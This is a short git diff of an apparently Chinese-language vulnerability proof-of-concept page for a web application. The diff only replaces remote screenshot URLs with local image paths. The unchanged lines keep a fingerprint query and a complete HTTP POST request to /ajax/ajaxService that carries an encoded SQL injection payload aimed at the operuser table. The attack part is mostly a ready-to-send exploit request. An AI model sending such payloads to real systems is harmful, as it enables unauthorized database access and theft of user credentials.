@@ -16,7 +16,7 @@ body="hjaxmanage.js" && (body="/template/signature/encryptionlock/websocket.js" 
 /templates/index/getpassword.jsp
 ```
 
-![效果图](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202408062352731.png)
+![效果图](images/qjtay202408062352731.png)
 
 ```yaml
 POST /ajax/ajaxService HTTP/1.1
@@ -27,4 +27,4 @@ Content-Type: application/x-www-form-urlencoded
 __type=extTrans&__xml={"functionId":"151211001137","sql":"select~20sys.fn_sqlvarbasetostr(HASHBYTES('MD5','1'))~20a~30~31~30~30~2c~31~20a~30~31~30~31~2c~31~20b~30~31~31~30~2c~31~20e~30~31~32~32~2c~31~20e~30~31a~31~2c~31~20dbase~2c~31~20a~30~30~30~30~20from~20operuser","nbase":"1"}
 ```
 
-![效果图](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202408062351899.png)
+![效果图](images/Ck8UJ202408062351899.png)
